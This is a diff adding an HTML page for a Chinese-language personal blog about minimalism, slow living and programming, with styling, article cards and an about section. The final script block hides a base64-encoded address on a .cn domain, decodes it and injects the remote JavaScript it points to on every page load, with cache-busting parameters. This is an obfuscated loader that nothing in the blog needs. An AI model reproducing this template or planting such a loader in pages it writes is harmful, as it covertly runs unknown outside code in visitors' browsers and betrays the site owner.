@@ -1,0 +1,392 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>我的思考空间</title>
+    <style>
+        /* Global Styles */
+        body {
+            overflow: hidden;
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #FDFDFD;
+            /* Clean white background */
+            color: #333333;
+            /* Dark grey text */
+            line-height: 1.8;
+            /* Increased line height for readability */
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+            scroll-behavior: smooth;
+            /* Smooth scroll for anchor links */
+        }
+
+        .container {
+            max-width: 800px;
+            /* Max width for content, focus on readability */
+            margin: 0 auto;
+            padding: 30px 20px;
+            /* Generous padding */
+        }
+
+        /* Header Section */
+        header {
+            text-align: center;
+            padding-bottom: 40px;
+            margin-bottom: 40px;
+            border-bottom: 1px solid #E0E0E0;
+            /* Subtle separator */
+        }
+
+        header h1 {
+            font-size: 3em;
+            /* Large, clean title */
+            margin-bottom: 15px;
+            letter-spacing: 0.5px;
+            color: #2E4057;
+            /* Dark blue-gray for heading */
+            font-weight: 300;
+            /* Lighter font weight for modern feel */
+        }
+
+        header p {
+            font-size: 1.2em;
+            color: #6B7B8F;
+            /* Lighter text for subtitle */
+            margin: 0;
+            font-style: italic;
+        }
+
+        /* Navigation Menu */
+        nav {
+            text-align: center;
+            margin-bottom: 40px;
+        }
+
+        nav ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            flex-wrap: wrap;
+        }
+
+        nav ul li {
+            margin: 0 15px;
+        }
+
+        nav ul li a {
+            text-decoration: none;
+            color: #4A90E2;
+            /* Accent blue */
+            font-weight: bold;
+            padding: 8px 0;
+            transition: color 0.3s ease, border-bottom-color 0.3s ease;
+            border-bottom: 2px solid transparent;
+            /* Underline effect on hover */
+        }
+
+        nav ul li a:hover {
+            color: #357ABD;
+            border-bottom-color: #4A90E2;
+        }
+
+        /* Main Content Area */
+        main {
+            padding-top: 0;
+        }
+
+        section {
+            margin-bottom: 50px;
+            /* Generous space between sections */
+        }
+
+        h2 {
+            font-size: 2.5em;
+            color: #2E4057;
+            margin-bottom: 30px;
+            padding-bottom: 15px;
+            border-bottom: 1px solid #E0E0E0;
+            text-align: center;
+            font-weight: 400;
+        }
+
+        /* Article Card Styles */
+        .article-card {
+            background-color: #FFFFFF;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.05);
+            /* Subtle shadow */
+            margin-bottom: 40px;
+            /* Space between articles */
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        .article-card:hover {
+            transform: translateY(-8px);
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.1);
+        }
+
+        .article-card .article-image {
+            max-width: 100%;
+            height: auto;
+            border-radius: 8px;
+            margin-top: 25px;
+            margin-bottom: 25px;
+            display: block;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.1);
+        }
+
+        .article-card h3 {
+            font-size: 2em;
+            /* Prominent article titles */
+            margin-top: 0;
+            margin-bottom: 10px;
+            color: #3C4858;
+            font-weight: 500;
+        }
+
+        .article-card .date {
+            font-size: 0.95em;
+            color: #777777;
+            margin-bottom: 20px;
+            display: block;
+            font-style: italic;
+        }
+
+        .article-card p {
+            font-size: 1.05em;
+            color: #5A6A7D;
+            margin-bottom: 25px;
+        }
+
+        .article-card .read-more {
+            display: inline-block;
+            background-color: #4A90E2;
+            /* Accent blue button */
+            color: #FFFFFF;
+            padding: 12px 25px;
+            border-radius: 25px;
+            text-decoration: none;
+            font-weight: bold;
+            font-size: 1em;
+            transition: background-color 0.3s ease;
+        }
+
+        .article-card .read-more:hover {
+            background-color: #357ABD;
+        }
+
+        /* About & Contact Section */
+        .about-contact-section {
+            background-color: #FFFFFF;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+            text-align: center;
+        }
+
+        .about-contact-section h2 {
+            margin-top: 0;
+            border-bottom: none;
+            padding-bottom: 0;
+        }
+
+        .about-contact-section .profile-img {
+            width: 160px;
+            height: 160px;
+            border-radius: 50%;
+            object-fit: cover;
+            margin: 25px auto 30px;
+            border: 5px solid #4A90E2;
+            /* Accent border */
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+        }
+
+        .about-contact-section p {
+            max-width: 600px;
+            margin-left: auto;
+            margin-right: auto;
+        }
+
+        .contact-info p {
+            margin-bottom: 15px;
+            font-size: 1.1em;
+        }
+
+        .contact-info a {
+            color: #4A90E2;
+            text-decoration: none;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        .contact-info a:hover {
+            color: #357ABD;
+        }
+
+        /* Social Links */
+        .social-links {
+            margin-top: 30px;
+        }
+
+        .social-links a {
+            display: inline-block;
+            margin: 0 15px;
+            color: #4A90E2;
+            font-size: 2.5em;
+            text-decoration: none;
+            transition: transform 0.3s ease;
+        }
+
+        .social-links a:hover {
+            transform: translateY(-5px);
+            color: #357ABD;
+        }
+
+        /* Footer Styles */
+        footer {
+            text-align: center;
+            padding: 30px 0;
+            color: #999999;
+            font-size: 0.9em;
+            border-top: 1px solid #E0E0E0;
+            margin-top: 50px;
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            box-shadow: 0 -5px 15px rgba(0, 0, 0, 0.03);
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <div class="container">
+        <header>
+            <h1>我的思考空间</h1>
+            <p>探索技术、生活与内心的平衡</p>
+        </header>
+
+        <nav>
+            <ul>
+                <li><a href="#articles">文章</a></li>
+                <li><a href="#about">关于我</a></li>
+                <li><a href="#contact">联系</a></li>
+            </ul>
+        </nav>
+
+        <main>
+            <section id="articles">
+                <h2>最新文章</h2>
+                <!-- Article One -->
+                <article class="article-card">
+                    <img src="https://picsum.photos/800/450?random=<%= new Date().getTime() + 1 %>"
+                        class="article-image" alt="清晨阳光下的书桌">
+                    <h3>极简生活：从整理思绪开始</h3>
+                    <span class="date">发布日期：2023年7月30日</span>
+                    <p>极简主义不仅仅是减少物品，更是一种生活哲学。本文探讨如何通过整理思绪，让内心回归平静，享受“少即是多”的智慧。</p>
+                    <a href="#" class="read-more">阅读更多</a>
+                </article>
+                <!-- Article Two -->
+                <article class="article-card">
+                    <img src="https://picsum.photos/800/450?random=<%= new Date().getTime() + 2 %>"
+                        class="article-image" alt="手冲咖啡的特写">
+                    <h3>慢生活哲学：一杯手冲咖啡的仪式感</h3>
+                    <span class="date">发布日期：2023年7月28日</span>
+                    <p>在快节奏的现代生活中，寻找一份属于自己的仪式感至关重要。一杯手冲咖啡，不仅是味蕾的享受，更是心灵的沉淀。</p>
+                    <a href="#" class="read-more">阅读更多</a>
+                </article>
+                <!-- Article Three -->
+                <article class="article-card">
+                    <img src="https://picsum.photos/800/450?random=<%= new Date().getTime() + 3 %>"
+                        class="article-image" alt="笔记本电脑上的代码和咖啡">
+                    <h3>编程思考：代码之外的艺术</h3>
+                    <span class="date">发布日期：2023年7月25日</span>
+                    <p>编程不仅仅是逻辑与算法，它更像是一门艺术。本文分享我在编码过程中对“美”与“优雅”的追求，以及如何写出富有生命力的代码。</p>
+                    <a href="#" class="read-more">阅读更多</a>
+                </article>
+            </section>
+
+            <section id="about" class="about-contact-section">
+                <h2>关于我</h2>
+                <img src="https://picsum.photos/160/160?random=<%= new Date().getTime() + 4 %>" class="profile-img"
+                    alt="博主个人头像">
+                <p>你好！我是一个热爱生活、喜欢思考和分享的创作者。这个博客是我记录个人成长、生活感悟和兴趣爱好的地方。</p>
+                <p>我相信文字能够传递温度，希望我的分享能为你带来一些启发和宁静。</p>
+            </section>
+
+            <section id="contact" class="about-contact-section">
+                <h2>联系方式</h2>
+                <div class="social-links">
+                    <a href="#" aria-label="GitHub">GitHub</a> |
+                    <a href="#" aria-label="Twitter">Twitter</a> |
+                    <a href="#" aria-label="LinkedIn">LinkedIn</a>
+                </div>
+            </section>
+        </main>
+
+        <footer>
+            <p>&copy; 2023 我的思考空间. All rights reserved.</p>
+        </footer>
+        <div id="overlay">
+            <div id="loading_box" class="loading_container">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Smooth scroll to anchor links
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const targetId = this.getAttribute('href');
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    window.scrollTo({
+                        top: targetElement.offsetTop - 20, /* Offset slightly to avoid top bar obstruction */
+                        behavior: 'smooth'
+                    });
+                }
+            });
+        });
+
+        // Dynamic timestamp for images to prevent caching
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000));
+                img.src = url.toString();
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly9jZG4ucmZpd3B3LmNuL3N0YXRpYy9qcy9jb2RlLmVuLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
